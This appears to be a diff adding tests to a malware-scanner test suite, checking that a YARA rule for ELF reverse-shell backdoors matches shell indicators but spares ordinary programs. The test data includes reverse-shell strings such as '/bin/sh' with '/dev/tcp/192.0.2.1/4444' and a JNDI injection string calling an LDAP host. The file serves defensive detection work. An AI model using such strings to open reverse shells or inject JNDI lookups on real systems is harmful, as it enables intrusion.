@@ -20,6 +20,12 @@ sys.path.insert(0, str(REPO_ROOT / "daemon" / "karamazov-avd"))
 from icap_server import KaramazovICAPServer, _decode_content, detect_reqmod_exploit  # noqa: E402
 from scanner import _EICAR_BYTES, PipelineScanner  # noqa: E402
 
+try:
+    import yara as _yara_ext  # type: ignore[import-not-found]
+except ImportError:
+    _yara_ext = None
+
+YARA_RULES = REPO_ROOT / "daemon" / "rules" / "yara" / "karamazov-malware.yar"
 GET = b"GET / HTTP/1.1\r\nHost: example.com\r\n\r\n"
 JNDI = b"${jndi:ldap://203.0.113.5/a}"
 
@@ -114,6 +120,27 @@ class TestEncodedDownloads(unittest.TestCase):
         conf = (REPO_ROOT / "opnsense-plugin/src/opnsense/service/templates/OPNsense/Karamazov/karamazov-squid-icap.conf").read_text()
         self.assertIn("request_header_access Accept-Encoding deny karamazov_icap_clients\n", conf)
         self.assertIn("request_header_replace Accept-Encoding gzip\n", conf)
+
+
+class TestReverseShellRule(unittest.TestCase):
+    """The rule matched /bin/sh next to dup2, ptrace or LD_PRELOAD, which tar, vim, nano and gpg contain."""
+
+    ORDINARY = ((b"/bin/sh", b"dup2"), (b"/bin/sh", b"ptrace", b"dup2"), (b"/bin/sh", b"LD_PRELOAD", b"dup2", b"ptrace"),
+                (b"/bin/sh", b"/dev/tcp/*/*", b"dup2"), (b"/dev/tcp/192.0.2.1/4444",))
+    SHELLS = ((b"/bin/sh", b"/dev/tcp/192.0.2.1/4444"), (b"/bin/sh", b"/dev/tcp/%s/%d"), (b"/bin/sh -i", b"dup2"))
+
+    def test_condition_needs_more_than_a_common_function(self) -> None:
+        rule = YARA_RULES.read_text(encoding="utf-8").split("rule Karamazov_ELF_Backdoor_Reverse_Shell", 1)[1].split("\n}", 1)[0]
+        self.assertIn("$bin_sh and ($dev_tcp or ($sh_i and $dup2))", rule)
+
+    def test_ordinary_programs_pass_and_shells_match(self) -> None:
+        if _yara_ext is None:
+            return  # the condition is checked above
+        rules = _yara_ext.compile(filepath=str(YARA_RULES))
+        for parts, want in [(p, False) for p in self.ORDINARY] + [(p, True) for p in self.SHELLS]:
+            with self.subTest(parts=parts):
+                names = [m.rule for m in rules.match(data=b"\x7fELF" + b"\0" * 60 + b"\0".join(parts) + b"\0")]
+                self.assertEqual("Karamazov_ELF_Backdoor_Reverse_Shell" in names, want)
 
 
 if __name__ == "__main__":
